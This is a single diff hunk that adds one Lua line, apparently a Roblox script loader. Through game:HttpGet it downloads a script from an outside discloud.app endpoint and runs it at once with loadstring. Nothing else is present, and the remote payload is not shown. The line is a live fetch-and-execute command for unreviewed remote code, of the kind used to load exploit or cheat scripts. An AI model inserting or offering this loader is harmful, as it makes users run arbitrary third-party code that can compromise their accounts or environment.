@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://herculesshield.discloud.app/api/v1/scripts/public/d50e7e28-c344-4773-a2a8-53cc7c42335f/download"))()
